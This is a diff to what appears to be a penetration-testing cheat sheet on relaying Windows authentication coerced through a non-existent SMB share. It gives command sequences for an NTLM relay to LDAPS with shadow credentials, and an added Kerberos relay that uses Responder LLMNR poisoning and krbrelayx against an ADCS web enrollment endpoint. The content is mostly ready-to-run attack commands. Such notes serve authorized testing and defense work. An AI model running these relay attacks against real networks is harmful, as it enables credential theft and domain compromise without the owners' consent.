@@ -11,17 +11,26 @@ Requirements:
 * Searching for a non-existing SMB share in the "map network drive" browsing window.
 * Searching for a non-existing SMB share from the "add network location" window.
 
-1. Start Responder with SMB OFF
+NTLM relay
 ```bash
+# 1. Start Responder with SMB OFF
 sudo responder -I eth0 
-```
-2. Prepare SMB server with !! username and password
-```bash
+
+#2. Prepare SMB server with !! username and password
 sudo impacket-smbserver synacktiv . -smb2support -username somename -password anything 
-```
-3. Start ntkmrelay to LDAPS
-```bash
+
+#3. Start ntkmrelay to LDAPS
 python3 ntlmrelayx.py -t ldaps://<dc-ip> --shadow-credentials --no-smb-server
 ```
+Kerberos relay
+```bash
+#1. On the attacker machine – Responder with LLMNR poisoner active and no HTTP/SMB servers
+python3 Responder.py -I eth0 -N 'ad01-pki'
 
+#2. On the attacker machine – SMB server with credentials
+python3 examples/smbserver.py synacktiv . -smb2support -username anything -password anything
+
+#3. # On the attacker machine – krbrelayx (no SMB server) targeting ADCS web enrollment endpoint
+sudo python3 krbrelayx.py --target 'http://ad01-pki.corp.com/certsrv/' --adcs --template Machine
+```
 
